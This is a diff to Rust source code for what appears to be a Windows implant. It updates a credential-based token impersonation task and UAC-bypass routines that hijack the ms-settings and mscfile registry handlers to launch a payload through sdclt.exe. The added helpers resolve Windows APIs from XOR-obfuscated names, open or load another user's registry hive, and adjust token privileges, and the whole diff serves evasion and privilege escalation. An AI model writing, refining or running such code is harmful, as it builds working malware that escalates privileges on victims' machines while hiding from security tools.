@@ -392,9 +392,13 @@ fn find_pid_by_hash(hashes: &[u32]) -> Option<u32> {
 fn token_make(v: &serde_json::Value) -> TaskOutput {
     use windows_sys::Win32::Foundation::CloseHandle;
 
-    let user   = match v.get("user").and_then(|s| s.as_str()) { Some(s) => s, None => return TaskOutput::failure("token-make: missing user") };
-    let pass   = match v.get("pass").and_then(|s| s.as_str()) { Some(s) => s, None => return TaskOutput::failure("token-make: missing pass") };
-    let domain = v.get("domain").and_then(|s| s.as_str()).unwrap_or(".");
+    let raw_user   = match v.get("user").and_then(|s| s.as_str()) { Some(s) => s, None => return TaskOutput::failure("token-make: missing user") };
+    let pass       = match v.get("pass").and_then(|s| s.as_str()) { Some(s) => s, None => return TaskOutput::failure("token-make: missing pass") };
+    let raw_domain = v.get("domain").and_then(|s| s.as_str()).unwrap_or(".");
+    let (domain, user) = match raw_user.find('\\') {
+        Some(pos) => (&raw_user[..pos], &raw_user[pos+1..]),
+        None      => (raw_domain, raw_user),
+    };
 
     let adv = adv_base();
     if adv == 0 { return TaskOutput::failure("token-make: advapi32 not found"); }
@@ -417,12 +421,12 @@ fn token_make(v: &serde_json::Value) -> TaskOutput {
     let pass_w:   Vec<u16> = pass.encode_utf16().chain(core::iter::once(0)).collect();
     let domain_w: Vec<u16> = domain.encode_utf16().chain(core::iter::once(0)).collect();
 
-    const LOGON32_LOGON_NETWORK: u32  = 3;
+    const LOGON32_LOGON_INTERACTIVE: u32 = 2;
     const LOGON32_PROVIDER_DEFAULT: u32 = 0;
 
     let mut token: isize = 0;
     let ok = unsafe { fn_logon(user_w.as_ptr(), domain_w.as_ptr(), pass_w.as_ptr(),
-        LOGON32_LOGON_NETWORK, LOGON32_PROVIDER_DEFAULT, &mut token) };
+        LOGON32_LOGON_INTERACTIVE, LOGON32_PROVIDER_DEFAULT, &mut token) };
     if ok == 0 || token == 0 {
         return TaskOutput::failure(&format!("token-make: LogonUserW failed for {domain}\\{user}"));
     }
@@ -497,10 +501,7 @@ fn reg_write_uac_key(cmd: &str) -> Result<(), String> {
 
 #[cfg(target_os = "windows")]
 fn reg_delete_uac_key() {
-    reg_delete_key("Software\\Classes\\ms-settings\\Shell\\Open\\command");
-    reg_delete_key("Software\\Classes\\ms-settings\\Shell\\Open");
-    reg_delete_key("Software\\Classes\\ms-settings\\Shell");
-    reg_delete_key("Software\\Classes\\ms-settings");
+    reg_delete_key_tree("Software\\Classes\\ms-settings");
 }
 
 #[cfg(target_os = "windows")]
@@ -510,17 +511,157 @@ fn reg_write_mscfile_key(cmd: &str) -> Result<(), String> {
 
 #[cfg(target_os = "windows")]
 fn reg_delete_mscfile_key() {
-    reg_delete_key("Software\\Classes\\mscfile\\shell\\open\\command");
-    reg_delete_key("Software\\Classes\\mscfile\\shell\\open");
-    reg_delete_key("Software\\Classes\\mscfile\\shell");
-    reg_delete_key("Software\\Classes\\mscfile");
+    reg_delete_key_tree("Software\\Classes\\mscfile");
 }
 
 // ── Registry helpers (HKCU, dynamic advapi32 calls) ──────────────────────────
+#[cfg(target_os = "windows")]
+fn reg_open_hkcu(access: u32) -> (isize, bool) {
+    const HKCU_CONST: isize = -2147483647isize;
+    const KEY_WRITE: u32 = 0x20006;
+    // "RegOpenCurrentUser\0" XOR 0x5A
+    const ROCU_ENC: [u8; 19] = [0x08,0x3F,0x3D,0x15,0x2A,0x3F,0x34,0x19,0x2F,0x28,0x28,0x3F,0x34,0x2E,0x0F,0x29,0x3F,0x28,0x5A];
+    let adv = adv_base();
+    if adv != 0 {
+        if let Some(p) = unsafe { adv_fn(adv, &ROCU_ENC) } {
+            type RegOpenCurrentUserFn = unsafe extern "system" fn(u32, *mut isize) -> i32;
+            let fn_rocu: RegOpenCurrentUserFn = unsafe { core::mem::transmute(p) };
+            let mut hkey: isize = 0;
+            if unsafe { fn_rocu(access, &mut hkey) } == 0 { return (hkey, true); }
+            if access != 0x6 { if unsafe { fn_rocu(0x6, &mut hkey) } == 0 { return (hkey, true); } }
+        }
+    }
+    open_hive_for_token_user(access).map(|h| (h, true)).unwrap_or((HKCU_CONST, false))
+}
+
+#[cfg(target_os = "windows")]
+fn open_hive_for_token_user(access: u32) -> Option<isize> {
+    const NTQIT_ENC: [u8; 24] = [0x14,0x2E,0x0B,0x2F,0x3F,0x28,0x23,0x13,0x34,0x3C,0x35,0x28,0x37,0x3B,0x2E,0x33,0x35,0x34,0x0E,0x35,0x31,0x3F,0x34,0x5A];
+    const NTDLL_ENC: [u8; 10] = [0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36,0x5A];
+    const ROKE_ENC:  [u8; 14] = [0x08,0x3F,0x3D,0x15,0x2A,0x3F,0x34,0x11,0x3F,0x23,0x1F,0x22,0x1B,0x5A];
+    type NtQueryInfoTokenFn = unsafe extern "system" fn(isize, u32, *mut u8, u32, *mut u32) -> i32;
+    type RegOpenKeyExAFn    = unsafe extern "system" fn(isize, *const u8, u32, u32, *mut isize) -> i32;
+    let ntdll = crate::loader::get_module_base(crate::obfs::dec(&NTDLL_ENC).as_ptr());
+    let adv = adv_base();
+    if ntdll == 0 || adv == 0 { return None; }
+    let p_nqit = unsafe { crate::loader::get_export_by_name(ntdll, crate::obfs::dec(&NTQIT_ENC).as_ptr()) }?;
+    let p_roke = unsafe { adv_fn(adv, &ROKE_ENC) }?;
+    let fn_nqit: NtQueryInfoTokenFn = unsafe { core::mem::transmute(p_nqit) };
+    let fn_roke: RegOpenKeyExAFn    = unsafe { core::mem::transmute(p_roke) };
+    const TOKEN_USER_CLASS: u32 = 1;
+    const CURRENT_PROC_TOKEN: isize = -4;
+    let mut buf = [0u8; 256];
+    let mut needed: u32 = 0;
+    if unsafe { fn_nqit(CURRENT_PROC_TOKEN, TOKEN_USER_CLASS, buf.as_mut_ptr(), buf.len() as u32, &mut needed) } != 0 {
+        return None;
+    }
+    let sid_ptr: *const u8 = unsafe { *(buf.as_ptr() as *const *const u8) };
+    if sid_ptr.is_null() { return None; }
+    let sid_str = sid_to_string_inline(sid_ptr)?;
+    const HKEY_USERS: isize = -2147483645isize;
+    let subkey_c = std::ffi::CString::new(sid_str.clone()).ok()?;
+    let mut hkey: isize = 0;
+    let r = unsafe { fn_roke(HKEY_USERS, subkey_c.as_ptr() as *const u8, 0, access, &mut hkey) };
+    if r == 0 { return Some(hkey); }
+    const MINIMAL: u32 = 0x6;
+    if access != MINIMAL {
+        let mut hkey_min: isize = 0;
+        let r_min = unsafe { fn_roke(HKEY_USERS, subkey_c.as_ptr() as *const u8, 0, MINIMAL, &mut hkey_min) };
+        if r_min == 0 { return Some(hkey_min); }
+    }
+    if hive_load_for_sid(&sid_str, adv) {
+        let mut hkey2: isize = 0;
+        let r2 = unsafe { fn_roke(HKEY_USERS, subkey_c.as_ptr() as *const u8, 0, MINIMAL, &mut hkey2) };
+        if r2 == 0 { return Some(hkey2); }
+    }
+    None
+}
+
+#[cfg(target_os = "windows")]
+fn hive_load_for_sid(sid_str: &str, adv: usize) -> bool {
+    const RQVE_ENC: [u8; 17] = [0x08,0x3F,0x3D,0x0B,0x2F,0x3F,0x28,0x23,0x0C,0x3B,0x36,0x2F,0x3F,0x1F,0x22,0x1B,0x5A];
+    const RLK_ENC:  [u8; 12] = [0x08,0x3F,0x3D,0x16,0x35,0x3B,0x3E,0x11,0x3F,0x23,0x1B,0x5A];
+    const ROKE_ENC: [u8; 14] = [0x08,0x3F,0x3D,0x15,0x2A,0x3F,0x34,0x11,0x3F,0x23,0x1F,0x22,0x1B,0x5A];
+    const RCK_ENC:  [u8; 12] = [0x08,0x3F,0x3D,0x19,0x36,0x35,0x29,0x3F,0x11,0x3F,0x23,0x5A];
+    const NAPT_ENC: [u8; 24] = [0x14,0x2E,0x1B,0x3E,0x30,0x2F,0x29,0x2E,0x0A,0x28,0x33,0x2C,0x33,0x36,0x3F,0x3D,0x3F,0x29,0x0E,0x35,0x31,0x3F,0x34,0x5A];
+    type RegOpenKeyExAFn    = unsafe extern "system" fn(isize, *const u8, u32, u32, *mut isize) -> i32;
+    type RegQueryValueExAFn = unsafe extern "system" fn(isize, *const u8, *mut u32, *mut u32, *mut u8, *mut u32) -> i32;
+    type RegCloseKeyFn      = unsafe extern "system" fn(isize) -> i32;
+    type RegLoadKeyAFn      = unsafe extern "system" fn(isize, *const u8, *const u8) -> i32;
+    type NtAdjPrivFn        = unsafe extern "system" fn(isize, u8, *const u32, u32, *mut u32, *mut u32) -> i32;
+    let ntdll = crate::loader::get_module_base(crate::obfs::dec(&[0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36,0x5A]).as_ptr());
+    let p_roke = unsafe { adv_fn(adv, &ROKE_ENC) };
+    let p_rqve = unsafe { adv_fn(adv, &RQVE_ENC) };
+    let p_rlk  = unsafe { adv_fn(adv, &RLK_ENC) };
+    let p_rck  = unsafe { adv_fn(adv, &RCK_ENC) };
+    let p_napt = if ntdll != 0 { unsafe { crate::loader::get_export_by_name(ntdll, crate::obfs::dec(&NAPT_ENC).as_ptr()) } } else { None };
+    let (fn_roke, fn_rqve, fn_rlk, fn_rck) = match (p_roke, p_rqve, p_rlk, p_rck) {
+        (Some(a), Some(b), Some(c), Some(d)) => (
+            unsafe { core::mem::transmute::<_, RegOpenKeyExAFn>(a) },
+            unsafe { core::mem::transmute::<_, RegQueryValueExAFn>(b) },
+            unsafe { core::mem::transmute::<_, RegLoadKeyAFn>(c) },
+            unsafe { core::mem::transmute::<_, RegCloseKeyFn>(d) },
+        ),
+        _ => return false,
+    };
+    if let Some(p) = p_napt {
+        let fn_napt: NtAdjPrivFn = unsafe { core::mem::transmute(p) };
+        let tp: [u32; 7] = [2, 17, 0, 2, 18, 0, 2];
+        unsafe { fn_napt(-4isize, 0u8, tp.as_ptr(), 28u32, core::ptr::null_mut(), core::ptr::null_mut()); }
+    }
+    const HKLM: isize = -2147483646isize;
+    const KEY_READ: u32 = 0x20019;
+    let profile_list_key = format!("SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\ProfileList\\{}", sid_str);
+    let pl_key_c = match std::ffi::CString::new(profile_list_key) { Ok(c) => c, Err(_) => return false };
+    let pip_val_c = match std::ffi::CString::new("ProfileImagePath") { Ok(c) => c, Err(_) => return false };
+    let mut hpl: isize = 0;
+    if unsafe { fn_roke(HKLM, pl_key_c.as_ptr() as *const u8, 0, KEY_READ, &mut hpl) } != 0 { return false; }
+    let mut path_buf = [0u8; 512];
+    let mut cb: u32 = path_buf.len() as u32;
+    let mut vtype: u32 = 0;
+    let qr = unsafe { fn_rqve(hpl, pip_val_c.as_ptr() as *const u8, core::ptr::null_mut(), &mut vtype, path_buf.as_mut_ptr(), &mut cb) };
+    unsafe { fn_rck(hpl) };
+    if qr != 0 || cb < 2 { return false; }
+    let path_len = path_buf[..cb as usize].iter().position(|&b| b == 0).unwrap_or(cb as usize);
+    let profile_path = match std::str::from_utf8(&path_buf[..path_len]) { Ok(s) => s, Err(_) => return false };
+    let hive_file = format!("{}\\NTUSER.DAT", profile_path);
+    let hive_file_c = match std::ffi::CString::new(hive_file) { Ok(c) => c, Err(_) => return false };
+    let sid_c = match std::ffi::CString::new(sid_str) { Ok(c) => c, Err(_) => return false };
+    const HKEY_USERS: isize = -2147483645isize;
+    let lr = unsafe { fn_rlk(HKEY_USERS, sid_c.as_ptr() as *const u8, hive_file_c.as_ptr() as *const u8) };
+    lr == 0 || lr == 32 || lr == 183
+}
+
+#[cfg(target_os = "windows")]
+fn sid_to_string_inline(sid: *const u8) -> Option<String> {
+    unsafe {
+        let rev       = *sid as u32;
+        let sub_count = *sid.add(1) as usize;
+        if rev != 1 || sub_count > 15 { return None; }
+        let auth: u64 = ((*sid.add(2) as u64) << 40) | ((*sid.add(3) as u64) << 32)
+                      | ((*sid.add(4) as u64) << 24) | ((*sid.add(5) as u64) << 16)
+                      | ((*sid.add(6) as u64) <<  8) |  (*sid.add(7) as u64);
+        let mut s = std::format!("S-{}-{}", rev, auth);
+        let sub = sid.add(8) as *const u32;
+        for i in 0..sub_count { s.push('-'); s.push_str(&(*sub.add(i)).to_string()); }
+        Some(s)
+    }
+}
+
+#[cfg(target_os = "windows")]
+fn reg_close_hkcu(h: isize, should_close: bool) {
+    if !should_close { return; }
+    type RegCloseKeyFn = unsafe extern "system" fn(isize) -> i32;
+    let adv = adv_base();
+    if adv == 0 { return; }
+    if let Some(p) = unsafe { adv_fn(adv, &[0x08,0x3F,0x3D,0x19,0x36,0x35,0x29,0x3F,0x11,0x3F,0x23,0x5A]) } {
+        let f: RegCloseKeyFn = unsafe { core::mem::transmute(p) };
+        unsafe { f(h) };
+    }
+}
 
 #[cfg(target_os = "windows")]
 fn reg_set_key_value(subkey: &str, value_name: &str, data: &str) -> Result<(), String> {
-    const HKCU: isize = -2147483647isize;
     const KEY_WRITE: u32 = 0x20006;
     const REG_SZ: u32 = 1;
 
@@ -544,23 +685,27 @@ fn reg_set_key_value(subkey: &str, value_name: &str, data: &str) -> Result<(), S
         _ => return Err("fn resolve failed".into()),
     };
 
+    let (hkcu, hkcu_owned) = reg_open_hkcu(KEY_WRITE);
     let sub = std::ffi::CString::new(subkey).map_err(|e| e.to_string())?;
     let mut hkey: isize = 0;
     let mut disp: u32 = 0;
-    let r = unsafe { fn_create(HKCU, sub.as_ptr() as *const u8, 0, core::ptr::null(), 0, KEY_WRITE, core::ptr::null(), &mut hkey, &mut disp) };
-    if r != 0 { return Err(format!("RegCreateKeyEx failed: {r}")); }
+    let r = unsafe { fn_create(hkcu, sub.as_ptr() as *const u8, 0, core::ptr::null(), 0, KEY_WRITE, core::ptr::null(), &mut hkey, &mut disp) };
+    if r != 0 {
+        reg_close_hkcu(hkcu, hkcu_owned);
+        return Err(format!("RegCreateKeyEx failed: {r}"));
+    }
 
     let vname = std::ffi::CString::new(value_name).map_err(|e| e.to_string())?;
     let data_c = std::ffi::CString::new(data).map_err(|e| e.to_string())?;
     let data_bytes = data_c.as_bytes_with_nul();
     unsafe { fn_set(hkey, vname.as_ptr() as *const u8, 0, REG_SZ, data_bytes.as_ptr(), data_bytes.len() as u32) };
     unsafe { fn_close(hkey) };
+    reg_close_hkcu(hkcu, hkcu_owned);
     Ok(())
 }
 
 #[cfg(target_os = "windows")]
 fn reg_delete_key(subkey: &str) {
-    const HKCU: isize = -2147483647isize;
     type RegDeleteKeyAFn = unsafe extern "system" fn(isize, *const u8) -> i32;
     let adv = adv_base();
     if adv == 0 { return; }
@@ -568,7 +713,24 @@ fn reg_delete_key(subkey: &str) {
     if let Some(p) = p {
         let f: RegDeleteKeyAFn = unsafe { core::mem::transmute(p) };
         let s = match std::ffi::CString::new(subkey) { Ok(s) => s, Err(_) => return };
-        unsafe { f(HKCU, s.as_ptr() as *const u8) };
+        let (hkcu, hkcu_owned) = reg_open_hkcu(0x20006);
+        unsafe { f(hkcu, s.as_ptr() as *const u8) };
+        reg_close_hkcu(hkcu, hkcu_owned);
+    }
+}
+
+#[cfg(target_os = "windows")]
+fn reg_delete_key_tree(subkey: &str) {
+    type RegDeleteTreeAFn = unsafe extern "system" fn(isize, *const u8) -> i32;
+    let adv = adv_base();
+    if adv == 0 { return; }
+    let p = unsafe { adv_fn(adv, &[0x08,0x3F,0x3D,0x1E,0x3F,0x36,0x3F,0x2E,0x3F,0x0E,0x28,0x3F,0x3F,0x1B,0x5A]) };
+    if let Some(p) = p {
+        let f: RegDeleteTreeAFn = unsafe { core::mem::transmute(p) };
+        let s = match std::ffi::CString::new(subkey) { Ok(s) => s, Err(_) => return };
+        let (hkcu, hkcu_owned) = reg_open_hkcu(0x20006);
+        unsafe { f(hkcu, s.as_ptr() as *const u8) };
+        reg_close_hkcu(hkcu, hkcu_owned);
     }
 }
 
@@ -715,7 +877,7 @@ fn uac_sdclt(v: &serde_json::Value) -> TaskOutput {
 
     let result = shell_execute_ex_system32("sdclt.exe");
     std::thread::sleep(std::time::Duration::from_millis(3000));
-    reg_delete_key(subkey);
+    reg_delete_key_tree(subkey);
 
     match result {
         Ok(()) => TaskOutput::success(b"uac-sdclt: payload launched".to_vec()),
